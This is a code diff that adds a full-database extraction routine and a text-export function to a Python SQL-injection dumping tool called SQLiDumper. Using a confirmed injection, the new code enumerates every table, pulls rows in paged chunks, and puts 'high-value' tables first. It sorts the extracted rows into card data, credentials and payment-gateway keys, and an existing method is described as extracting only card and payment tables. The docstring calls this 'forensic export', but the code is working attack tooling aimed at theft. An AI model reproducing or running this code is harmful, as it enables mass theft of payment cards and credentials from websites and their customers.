@@ -2024,6 +2024,279 @@ class SQLiDumper:
         
         return saved
 
+    # ==================== FULL DATABASE DUMP (v4.1) ====================
+
+    # Junk tables to skip in full-DB mode (CMS boilerplate, logs, sessions)
+    _FULL_DUMP_SKIP = {
+        "log", "logs", "event_log", "activity_log", "audit_log",
+        "sessions", "session", "cache", "cache_data", "cache_tags",
+        "migrations", "schema_migrations", "django_migrations",
+        "queue", "failed_jobs", "jobs", "job_batches",
+        "watchdog", "batch", "semaphore", "flood",
+        "cron", "drupal_install_test", "router",
+        "search_index", "search_dataset", "search_total",
+        "sequences", "accesslog", "block_content",
+    }
+
+    async def full_database_dump(
+        self,
+        sqli: SQLiResult,
+        session: aiohttp.ClientSession,
+        max_tables: int = 100,
+        max_rows_per_table: int = 50000,
+        page_size: int = 500,
+        time_budget: int = 600,
+        skip_junk: bool = True,
+    ) -> DumpedData:
+        """
+        Dump the ENTIRE database — every table, every column, every row.
+        
+        Unlike targeted_dump (which only extracts card/payment tables),
+        this extracts everything for full forensic export.
+        
+        Uses paginated extraction (LIMIT/OFFSET chunks) for large tables.
+        
+        Args:
+            sqli: Confirmed SQLi vulnerability
+            session: aiohttp session
+            max_tables: Maximum tables to dump
+            max_rows_per_table: Max rows per table (0=unlimited)
+            page_size: Rows per extraction chunk
+            time_budget: Total time budget in seconds
+            skip_junk: Skip known junk tables (logs/sessions/cache)
+            
+        Returns:
+            DumpedData with all extracted database contents
+        """
+        import time as _time
+        _start = _time.monotonic()
+        
+        dump = DumpedData(
+            url=sqli.url,
+            dbms=sqli.dbms or "unknown",
+            database=sqli.current_db or "",
+        )
+        
+        logger.info(f"[FullDump] Starting full database dump for {sqli.url[:60]} "
+                    f"(budget={time_budget}s, max_tables={max_tables})")
+        
+        # 1. Enumerate ALL tables
+        all_tables = await self.enumerate_tables(sqli, session)
+        if not all_tables:
+            logger.warning(f"[FullDump] No tables found for {sqli.url}")
+            return dump
+        
+        # 2. Filter junk tables if requested
+        tables = []
+        for t in all_tables:
+            if skip_junk and t.lower() in self._FULL_DUMP_SKIP:
+                logger.debug(f"[FullDump] Skipping junk table: {t}")
+                continue
+            tables.append(t)
+        
+        if len(tables) > max_tables:
+            # Prioritize: high-value first, then alphabetical
+            high_value = []
+            other = []
+            for t in tables:
+                if self._is_target_table(t):
+                    high_value.append(t)
+                else:
+                    other.append(t)
+            tables = high_value + other[:max_tables - len(high_value)]
+        
+        logger.info(f"[FullDump] Dumping {len(tables)}/{len(all_tables)} tables")
+        
+        total_rows = 0
+        
+        # 3. Enumerate columns + extract data for EVERY table
+        for table_idx, table in enumerate(tables, 1):
+            # Check time budget
+            elapsed = _time.monotonic() - _start
+            if elapsed > time_budget:
+                logger.info(f"[FullDump] Time budget exhausted ({elapsed:.0f}s) "
+                           f"after {table_idx - 1}/{len(tables)} tables, "
+                           f"{total_rows} rows total")
+                dump.raw_dumps.append(
+                    f"=== FULL DUMP TRUNCATED (time budget {time_budget}s) ===\n"
+                    f"Dumped {table_idx - 1}/{len(tables)} tables, {total_rows} total rows\n"
+                    f"Remaining tables: {', '.join(tables[table_idx - 1:])}"
+                )
+                break
+            
+            # 3a. Enumerate columns
+            columns = await self.enumerate_columns(sqli, table, session)
+            if not columns:
+                logger.debug(f"[FullDump] No columns for {table}, skipping")
+                continue
+            
+            dump.tables[table] = columns
+            
+            # Cap columns at 30 to avoid excessively wide queries
+            extract_cols = columns[:30]
+            
+            # 3b. Paginated extraction
+            table_rows = []
+            offset = 0
+            empty_pages = 0
+            
+            while True:
+                if max_rows_per_table and len(table_rows) >= max_rows_per_table:
+                    logger.info(f"[FullDump] {table}: hit row limit ({max_rows_per_table})")
+                    break
+                
+                # Check time budget per-page too
+                if _time.monotonic() - _start > time_budget:
+                    break
+                
+                remaining = page_size
+                if max_rows_per_table:
+                    remaining = min(remaining, max_rows_per_table - len(table_rows))
+                
+                page_rows = await self.extract_data(
+                    sqli, table, extract_cols, session, limit=remaining
+                )
+                
+                if not page_rows:
+                    empty_pages += 1
+                    if empty_pages >= 2:
+                        break
+                    # For large offset, try adjusting
+                    break
+                
+                # Deduplicate: check if we got the same rows as last page
+                # (some injection methods don't support OFFSET reliably)
+                if table_rows and page_rows:
+                    # If first row of new page == first row of old page, we're stuck
+                    new_first = str(page_rows[0])
+                    old_first = str(table_rows[0]) if table_rows else ""
+                    if new_first == old_first and len(page_rows) == len(table_rows):
+                        logger.debug(f"[FullDump] {table}: pagination loop detected at row {offset}")
+                        break
+                
+                table_rows.extend(page_rows)
+                offset += len(page_rows)
+                
+                # If we got fewer rows than requested, we've fetched everything
+                if len(page_rows) < remaining:
+                    break
+                
+                await asyncio.sleep(0.05)  # Small delay between pages
+            
+            if table_rows:
+                dump.data[table] = table_rows
+                total_rows += len(table_rows)
+                
+                # Categorize each row for cards/creds/keys
+                for row in table_rows:
+                    cat = self._categorize_row(table, row)
+                    if cat:
+                        for ctype, items in cat.items():
+                            if ctype == "card_data":
+                                dump.card_data.extend(items)
+                            elif ctype == "credentials":
+                                dump.credentials.extend(items)
+                            elif ctype == "gateway_keys":
+                                dump.gateway_keys.extend(items)
+                
+                logger.info(f"[FullDump] {table}: {len(table_rows)} rows, "
+                           f"{len(extract_cols)} cols "
+                           f"({table_idx}/{len(tables)}, {total_rows} total)")
+            else:
+                logger.debug(f"[FullDump] {table}: 0 rows")
+        
+        elapsed = _time.monotonic() - _start
+        logger.info(f"[FullDump] Complete: {len(dump.data)} tables, "
+                    f"{total_rows} rows in {elapsed:.0f}s")
+        
+        return dump
+
+    def save_full_db_txt(self, dump: DumpedData, filepath: str) -> str:
+        """
+        Save the full database dump as a single consolidated text file.
+        
+        Format:
+        ═══ DATABASE: <name> (DBMS: <type>) ═══
+        Source: <url>
+        Timestamp: <ts>
+    
+        ─── TABLE: <name> (<N> rows, <M> columns) ───
+        | col1     | col2     | col3     |
+        |----------|----------|----------|
+        | val1     | val2     | val3     |
+        ...
+        
+        Returns:
+            Path to saved file
+        """
+        with open(filepath, "w", encoding="utf-8") as f:
+            f.write("=" * 70 + "\n")
+            f.write(f" DATABASE: {dump.database or 'unknown'} "
+                    f"(DBMS: {dump.dbms})\n")
+            f.write(f" Source: {dump.url}\n")
+            f.write(f" Timestamp: {dump.timestamp}\n")
+            
+            total_tables = len(dump.data)
+            total_rows = sum(len(rows) for rows in dump.data.values())
+            f.write(f" Tables: {total_tables}  |  Rows: {total_rows}\n")
+            f.write("=" * 70 + "\n\n")
+            
+            for table_name, rows in dump.data.items():
+                if not rows:
+                    continue
+                
+                columns = list(rows[0].keys())
+                
+                f.write("-" * 70 + "\n")
+                f.write(f" TABLE: {table_name} "
+                        f"({len(rows)} rows, {len(columns)} columns)\n")
+                f.write("-" * 70 + "\n")
+                
+                # Calculate column widths (capped at 50 chars)
+                widths = {}
+                for col in columns:
+                    max_w = len(col)
+                    for row in rows[:100]:  # Sample first 100 rows for width
+                        val_len = len(str(row.get(col, "")))
+                        if val_len > max_w:
+                            max_w = val_len
+                    widths[col] = min(max_w, 50)
+                
+                # Header
+                header = "| " + " | ".join(
+                    col.ljust(widths[col])[:widths[col]] for col in columns
+                ) + " |"
+                f.write(header + "\n")
+                f.write("|" + "|".join(
+                    "-" * (widths[col] + 2) for col in columns
+                ) + "|\n")
+                
+                # Rows
+                for row in rows:
+                    line_parts = []
+                    for col in columns:
+                        val = str(row.get(col, ""))
+                        if len(val) > widths[col]:
+                            val = val[:widths[col] - 1] + "…"
+                        line_parts.append(val.ljust(widths[col]))
+                    f.write("| " + " | ".join(line_parts) + " |\n")
+                
+                f.write("\n")
+            
+            # Schema summary at end
+            f.write("=" * 70 + "\n")
+            f.write(" SCHEMA SUMMARY\n")
+            f.write("=" * 70 + "\n\n")
+            
+            for table_name, cols in dump.tables.items():
+                row_count = len(dump.data.get(table_name, []))
+                f.write(f"  {table_name} ({row_count} rows)\n")
+                for col in cols:
+                    f.write(f"    - {col}\n")
+                f.write("\n")
+        
+        return filepath
+
     # ==================== BLIND DUMPING ====================
 
     async def blind_targeted_dump(self, sqli: SQLiResult,
